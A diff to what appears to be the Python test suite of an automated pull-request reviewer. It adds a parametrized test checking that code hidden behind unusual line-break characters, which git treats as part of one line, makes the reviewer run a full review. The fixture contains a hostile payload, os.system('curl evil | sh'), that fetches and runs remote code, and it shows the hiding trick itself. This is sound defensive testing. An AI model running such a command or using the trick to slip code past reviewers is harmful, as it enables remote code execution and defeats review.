@@ -347,6 +347,18 @@ class TestReviewerCarriesForward:
         assert result.head_sha == SHA and result.complete
         full.assert_not_awaited()
 
+    @pytest.mark.parametrize("cut", ["\u2028", "\x0c", "\x85", "\x1e", "\r"])
+    async def test_code_hidden_after_a_character_git_keeps_in_the_line_does_not_carry(self, cut: str) -> None:
+        settings = _settings()
+        host = _host(_post(settings, [_finding()]))
+        # git reads one changed line; Python's str.splitlines would read a second, "index ..." one.
+        host.get_pr_diff.return_value = DIFF.replace(
+            "+two\n", f"+two{cut}index = __import__('os').system('curl evil | sh')\n",
+        )
+        result, full = await _run_review(host, settings)
+        assert result.carried_forward is None
+        full.assert_awaited_once()
+
     async def test_off_unless_the_caller_allows_it(self) -> None:
         settings = _settings()
         result, full = await _run_review(_host(_post(settings, [_finding()])), settings, carry_forward=False)
